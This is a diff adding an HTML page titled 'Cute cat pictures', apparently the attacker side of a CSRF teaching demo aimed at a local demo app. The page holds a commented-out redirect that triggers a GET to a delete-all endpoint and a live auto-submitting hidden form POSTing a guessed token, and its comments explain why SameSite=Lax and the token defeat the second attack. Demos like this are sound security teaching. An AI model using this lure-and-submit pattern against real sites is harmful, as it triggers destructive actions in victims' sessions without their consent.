@@ -1,0 +1,25 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Cute cat pictures</title>
+</head>
+<body>
+  <h1>Loading cat pictures...</h1>
+
+  <!-- Attack 1: GET that changes state. SameSite=Lax cookies ARE sent on a
+       top-level navigation, so the victim's demo_session cookie goes along.
+       Uncomment ONE of the lines below to try. -->
+
+  <!-- <meta http-equiv="refresh" content="1; url=http://localhost:8000/demo/csrf/delete-all"> -->
+  <!-- <script>setTimeout(() => location.href = "http://localhost:8000/demo/csrf/delete-all", 1000)</script> -->
+
+  <!-- Attack 2: cross-site POST via auto-submitting form against the SAFE endpoint.
+       Fails twice over: SameSite=Lax drops the cookie on cross-site POST,
+       and the attacker doesn't know the CSRF token. -->
+  <form id="f" method="POST" action="http://localhost:8000/demo/csrf/delete-all-safe">
+    <input type="hidden" name="csrf_token" value="guess">
+  </form>
+  <script>setTimeout(() => document.getElementById("f").submit(), 1500)</script>
+</body>
+</html>
